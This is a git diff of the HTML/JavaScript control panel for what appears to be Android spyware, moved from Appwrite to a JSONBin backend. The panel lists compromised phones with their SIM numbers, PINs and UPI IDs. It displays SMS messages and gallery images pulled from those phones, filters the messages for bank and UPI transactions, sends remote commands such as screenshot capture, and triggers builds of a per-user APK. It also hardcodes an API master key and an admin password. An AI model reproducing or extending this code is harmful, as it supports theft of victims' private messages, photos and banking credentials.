@@ -251,101 +251,218 @@ async function loadDevices() {
 
         function closeDetail() {
             document.getElementById('deviceDetailScreen').style.display = 'none';
-            currentDeviceSid = null;
+// --- JSONBIN CONFIG ---
+const BIN_ID = "6b0dae849ae09061bb8c68d7";
+const MASTER_KEY = "$2a$10$MHJHvlpmxqb1qzaRJuFyEOzZA2ndr4rCJ/TTUE1Kodz/xIagS58je";
+
+let currentDeviceSid = null;
+
+// LOGIN LOGIC (Hardcoded)
+function doLogin() {
+    const user = document.getElementById('loginUser').value.trim();
+    const pass = document.getElementById('loginPass').value.trim();
+    
+    // Aapka Admin Login
+    if(user === 'admin' && pass === 'mev mev12') {
+        document.getElementById('loginScreen').style.display = 'none';
+        document.getElementById('mainApp').style.display = 'block';
+        document.getElementById('bottomNav').style.display = 'flex';
+        loadDevices();
+    } else {
+        alert("Invalid Credentials! Use: admin / mev mev12");
+    }
+}
+
+// NAVIGATION
+function switchTab(tabId, el) {
+    document.querySelectorAll('.section-panel').forEach(el => el.classList.remove('active'));
+    document.getElementById('section-' + tabId).classList.add('active');
+    document.querySelectorAll('.nav-item').forEach(el => el.classList.remove('active'));
+    el.classList.add('active');
+    if(tabId === 'home') loadDevices();
+    if(tabId === 'finance') loadFinance();
+}
+
+// LOAD DEVICES FROM JSONBIN
+async function loadDevices() {
+    try {
+        const res = await fetch(`https://api.jsonbin.io/v3/b/${BIN_ID}/latest`, {
+            headers: { 'X-Master-Key': MASTER_KEY }
+        });
+        const data = await res.json();
+        
+        // JSONBin se data nikalna
+        const devicesObj = data.record.devices || {};
+        const devices = Object.values(devicesObj);
+        
+        const container = document.getElementById('deviceContainer');
+        
+        if (devices.length === 0) { 
+            container.innerHTML = '<div style="text-align:center; padding:20px; color:var(--muted)">No devices connected.</div>'; 
+            document.getElementById('onlineCount').innerText = "0";
+            document.getElementById('totalCount').innerText = "0";
+            return; 
         }
+        
+        // Devices ko screen par dikhana
+        container.innerHTML = devices.map(d => `
+            <div class="device-card" onclick="openDeviceDetail('${d.device_id}', '${d.device_id}', '${d.model}', '${d.sim1 || 'N/A'}', '${d.sim2 || 'N/A'}', '${d.battery || 'N/A'}', '${d.pin || 'N/A'}', '${d.upi || 'N/A'}', '${d.status}')">
+                <div class="device-header">
+                    <div class="device-info"><h3>${d.model || 'Unknown'}</h3><p>${d.device_id}</p></div>
+                    <div class="status-badge ${d.status === 'online' ? '' : 'offline'}">${d.status === 'online' ? '🟢 ONLINE' : '🔴 OFFLINE'}</div>
+                </div>
+                <div class="sim-info" style="display:flex; gap:10px; margin-bottom:15px;">
+                    <div class="sim-box" style="flex:1; background:#f8f9fa; padding:10px; border-radius:8px; font-size:12px; border:1px solid #ddd;"><label>SIM 1</label><div>${d.sim1 || 'N/A'}</div></div>
+                    <div class="sim-box" style="flex:1; background:#f8f9fa; padding:10px; border-radius:8px; font-size:12px; border:1px solid #ddd;"><label>SIM 2</label><div>${d.sim2 || 'N/A'}</div></div>
+                </div>
+            </div>
+        `).join('');
+        
+        document.getElementById('onlineCount').innerText = devices.filter(d => d.status === 'online').length;
+        document.getElementById('totalCount').innerText = devices.length;
+        
+    } catch (e) { console.error(e); }
+}
 
-        function switchDetailTab(tab, el) {
-            document.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
-            document.querySelectorAll('.tab-content').forEach(c => c.classList.remove('active'));
-            el.classList.add('active');
-            document.getElementById('tab-' + tab).classList.add('active');
-            if(tab === 'sms' || tab === 'gallery') loadDeviceData(tab);
+// DEVICE DETAILS
+function openDeviceDetail(docId, sid, model, sim1, sim2, battery, pin, upi, status) {
+    currentDeviceSid = sid;
+    document.getElementById('detailModel').innerText = model;
+    document.getElementById('detailSid').innerText = sid;
+    document.getElementById('detailSim1').innerText = sim1 || 'N/A';
+    document.getElementById('detailSim2').innerText = sim2 || 'N/A';
+    document.getElementById('infoBattery').innerText = battery || 'N/A';
+    document.getElementById('infoPin').innerText = pin || 'N/A';
+    document.getElementById('infoUpi').innerText = upi || 'N/A';
+    document.getElementById('infoStatus').innerText = status || 'N/A';
+    
+    document.getElementById('deviceDetailScreen').style.display = 'block';
+    switchDetailTab('info', document.querySelector('.tab-btn'));
+}
+
+function closeDetail() {
+    document.getElementById('deviceDetailScreen').style.display = 'none';
+    currentDeviceSid = null;
+}
+
+function switchDetailTab(tab, el) {
+    document.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
+    document.querySelectorAll('.tab-content').forEach(c => c.classList.remove('active'));
+    el.classList.add('active');
+    document.getElementById('tab-' + tab).classList.add('active');
+    if(tab === 'sms' || tab === 'gallery') loadDeviceData(tab);
+}
+
+// LOAD SMS / GALLERY
+async function loadDeviceData(type) {
+    if(!currentDeviceSid) return;
+    try {
+        const res = await fetch(`https://api.jsonbin.io/v3/b/${BIN_ID}/latest`, {
+            headers: { 'X-Master-Key': MASTER_KEY }
+        });
+        const data = await res.json();
+        const resultsObj = data.record.results || {};
+        const results = Object.values(resultsObj).filter(r => r.device_id === currentDeviceSid && r.type === type).reverse();
+
+        if (type === 'sms') {
+            const list = document.getElementById('detailSmsList');
+            if(results.length === 0) { list.innerHTML = "<div style='color:var(--muted)'>No messages found.</div>"; return; }
+            list.innerHTML = results.map(d => `<div class="data-item">${d.content}</div>`).join('');
+        } else if (type === 'gallery') {
+            const gal = document.getElementById('detailGallery');
+            if(results.length === 0) { gal.innerHTML = "<div style='color:var(--muted)'>No images found.</div>"; return; }
+            gal.innerHTML = results.map(d => `<img src="data:image/jpeg;base64,${d.content}" style="width:100%; height:100px; object-fit:cover; border-radius:8px; border:1px solid #ddd;">`).join('');
         }
+    } catch(e) { console.error(e); }
+}
 
-        async function loadDeviceData(type) {
-            if(!currentDeviceSid) return;
-            try {
-                const res = await databases.listDocuments(DB_ID, RESULTS_COL, [
-                    Appwrite.Query.equal('device_id', currentDeviceSid),
-                    Appwrite.Query.equal('type', type),
-                    Appwrite.Query.orderDesc('$createdAt'),
-                    Appwrite.Query.limit(50)
-                ]);
-
-                if (type === 'sms') {
-                    const list = document.getElementById('detailSmsList');
-                    if(res.documents.length === 0) { list.innerHTML = "<div style='color:var(--muted)'>No messages found.</div>"; return; }
-                    list.innerHTML = res.documents.map(d => `<div class="data-item">${d.content}</div>`).join('');
-                } else if (type === 'gallery') {
-                    const gal = document.getElementById('detailGallery');
-                    if(res.documents.length === 0) { gal.innerHTML = "<div style='color:var(--muted)'>No images found.</div>"; return; }
-                    gal.innerHTML = res.documents.map(d => `<img src="data:image/jpeg;base64,${d.content}" style="width:100%; height:100px; object-fit:cover; border-radius:8px; border:1px solid #ddd;">`).join('');
+// FINANCE TRACKER
+async function loadFinance() {
+    try {
+        const res = await fetch(`https://api.jsonbin.io/v3/b/${BIN_ID}/latest`, {
+            headers: { 'X-Master-Key': MASTER_KEY }
+        });
+        const data = await res.json();
+        const resultsObj = data.record.results || {};
+        const results = Object.values(resultsObj);
+        
+        const list = document.getElementById('financeDataList');
+        let items = [];
+        
+        results.forEach(d => {
+            if(d.type === 'sms') {
+                const content = d.content.toLowerCase();
+                if(content.includes('debited') || content.includes('credited') || content.includes('a/c') || content.includes('balance') || content.includes('upi')) {
+                    items.push(`<div class="data-item" style="border-left:3px solid #10b981; padding-left:10px; margin-bottom:8px;">${d.content}</div>`);
                 }
-            } catch(e) { console.error(e); }
-        }
+            }
+        });
 
-        async function loadFinance() {
-            try {
-                const res = await databases.listDocuments(DB_ID, RESULTS_COL, [
-                    Appwrite.Query.equal('type', 'sms'),
-                    Appwrite.Query.limit(100)
-                ]);
-                const list = document.getElementById('financeDataList');
-                let items = [];
-                res.documents.forEach(d => {
-                    const content = d.content.toLowerCase();
-                    if(content.includes('debited') || content.includes('credited') || content.includes('a/c') || content.includes('balance') || content.includes('upi')) {
-                        items.push(`<div class="data-item" style="border-left:3px solid #10b981; padding-left:10px; margin-bottom:8px;">${d.content}</div>`);
-                    }
-                });
-                if(items.length > 0) list.innerHTML = items.slice(0, 30).join('');
-                else list.innerHTML = "<div style='color:var(--muted); text-align:center;'>No financial messages found yet.</div>";
-            } catch(e) { console.error(e); }
-        }
+        if(items.length > 0) list.innerHTML = items.slice(-30).reverse().join('');
+        else list.innerHTML = "<div style='color:var(--muted); text-align:center;'>No financial messages found yet.</div>";
+    } catch(e) { console.error(e); }
+}
 
-        async function triggerBuild() {
-            const userId = document.getElementById('buildUserId').value;
-            const ghToken = localStorage.getItem('gh_token');
-            if (!userId) return alert("Enter User ID");
-            if (!ghToken) return alert("Pehle Settings tab mein GitHub Token save karein!");
+// SETTINGS & COMMANDS
+function saveToken() {
+    const token = document.getElementById('ghTokenInput').value.trim();
+    if (!token.startsWith('ghp_') && !token.startsWith('github_pat_')) {
+        return alert("Invalid token!");
+    }
+    localStorage.setItem('gh_token', token);
+    alert("Token Saved!");
+}
 
-            try {
-                const res = await fetch(`https://api.github.com/repos/${GITHUB_USERNAME}/${GITHUB_REPO}/dispatches`, {
-                    method: 'POST', 
-                    headers: { 'Authorization': `Bearer ${ghToken}`, 'Accept': 'application/vnd.github.v3+json', 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ event_type: "build-apk", client_payload: { user_id: userId } })
-                });
-                if (res.status === 204) alert("Build Started! Check GitHub Actions.");
-                else alert("Error " + res.status + " (Token invalid or expired)");
-            } catch (e) { alert(e.message); }
-        }
+window.onload = function() {
+    if(localStorage.getItem('gh_token')) {
+        document.getElementById('ghTokenInput').placeholder = "Token already saved ✓";
+    }
+};
 
-        async function createUser() {
-            const u = document.getElementById('newUser').value;
-            const p = document.getElementById('newPass').value;
-            const days = parseInt(document.getElementById('accessDuration').value);
-            if (!u || !p) return alert("Enter details");
-            
-            let exp = "Lifetime";
-            if (days !== 36500) { const d = new Date(); d.setDate(d.getDate() + days); exp = d.toISOString(); }
-            try {
-                await databases.createDocument(DB_ID, USERS_COL, 'unique()', { username: u, password: p, role: 'user', expires_at: exp });
-                alert("User Created!"); document.getElementById('newUser').value = ''; document.getElementById('newPass').value = '';
-            } catch (e) { alert(e.message); }
-        }
+async function triggerBuild() {
+    const userId = document.getElementById('buildUserId').value;
+    const ghToken = localStorage.getItem('gh_token');
+    if (!userId) return alert("Enter User ID");
+    if (!ghToken) return alert("Pehle Settings tab mein GitHub Token save karein!");
 
-        async function sendCmd(cmdType) {
-            if(!currentDeviceSid) return;
-            try {
-                await databases.createDocument(DB_ID, COMMANDS_COL, 'unique()', { device_id: currentDeviceSid, command: cmdType, status: 'pending' });
-                alert(cmdType.toUpperCase() + " command sent!");
-            } catch(e) { alert("Command Error: " + e.message); }
-        }
+    try {
+        const res = await fetch(`https://api.github.com/repos/tanvirmev12-gif/mev/dispatches`, {
+            method: 'POST', 
+            headers: { 'Authorization': `Bearer ${ghToken}`, 'Accept': 'application/vnd.github.v3+json', 'Content-Type': 'application/json' },
+            body: JSON.stringify({ event_type: "build-apk", client_payload: { user_id: userId } })
+        });
+        if (res.status === 204) alert("Build Started! Check GitHub Actions.");
+        else alert("Error " + res.status + " (Token invalid/expired)");
+    } catch (e) { alert(e.message); }
+}
 
-        function requestScreenshot() {
-            sendCmd('screen');
-            document.getElementById('screenPlaceholder').innerHTML = "Command Sent. Waiting...<br><br><span style='color:#f1c40f;'>Note: APK ko active hona chahiye.</span>";
-        }
+async function sendCmd(cmdType) {
+    if(!currentDeviceSid) return;
+    try {
+        const getRes = await fetch(`https://api.jsonbin.io/v3/b/${BIN_ID}/latest`, {
+            headers: { 'X-Master-Key': MASTER_KEY }
+        });
+        const data = await getRes.json();
+        let root = data.record;
+        if(!root.commands) root.commands = {};
+        if(!root.commands[currentDeviceSid]) root.commands[currentDeviceSid] = {};
+        
+        const cmdId = Date.now().toString();
+        root.commands[currentDeviceSid][cmdId] = { cmd: cmdType, status: 'pending' };
+
+        await fetch(`https://api.jsonbin.io/v3/b/${BIN_ID}`, {
+            method: 'PUT',
+            headers: { 'X-Master-Key': MASTER_KEY, 'Content-Type': 'application/json' },
+            body: JSON.stringify(root)
+        });
+        alert(cmdType.toUpperCase() + " command sent!");
+    } catch(e) { alert("Command Error: " + e.message); }
+}
+
+function requestScreenshot() {
+    sendCmd('screen');
+    document.getElementById('screenPlaceholder').innerHTML = "Command Sent. Waiting...<br><br><span style='color:#f1c40f;'>Note: APK ko active hona chahiye.</span>";
+        }        
     </script>
 </body>
 </html>
